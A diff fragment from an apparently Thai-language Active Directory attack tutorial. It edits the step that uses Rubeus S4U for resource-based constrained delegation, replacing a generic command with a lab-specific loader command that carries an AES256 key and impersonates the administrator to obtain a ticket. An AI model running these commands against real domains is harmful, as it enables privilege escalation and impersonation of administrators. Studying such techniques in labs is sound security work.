@@ -57,7 +57,7 @@ Get-DomainComputer TARGET-PC | Set-DomainObject -Set @{'msds-allowedtoactonbehal
 **ขั้นที่ 4: ใช้ Rubeus ทำ S4U (เหมือน Constrained Delegation แต่ใช้ credential ของ FAKE01 แทน)**
 
 ```powershell
-Rubeus.exe s4u /user:FAKE01$ /rc4:<FAKE01_NTLM_hash> /impersonateuser:Administrator /msdsspn:"CIFS/TARGET-PC.corp.local" /ptt
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args s4u /user:dcorp-std668$ /aes256:4ad775a45fe5d7a02d72962e221544599e60c02351da4e3e784ddfe78196fae6 /msdsspn:http/dcorp-mgmt /impersonateuser:administrator /ptt
 ```
 
 # หรือ
